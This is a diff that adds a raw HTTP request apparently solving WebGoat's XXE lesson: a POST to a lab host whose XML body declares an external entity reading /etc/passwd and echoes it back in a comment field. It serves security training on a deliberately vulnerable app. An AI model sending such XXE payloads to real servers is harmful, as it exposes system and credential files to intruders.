@@ -1,0 +1,7 @@
+POST /WebGoat/xxe/content-type HTTP/1.1
+Host: webgoat.lab.local
+Content-Type: application/xml
+
+<?xml version="1.0"?>
+<!DOCTYPE c [<!ENTITY x SYSTEM "file:///etc/passwd">]>
+<comment><text>&x;</text></comment>
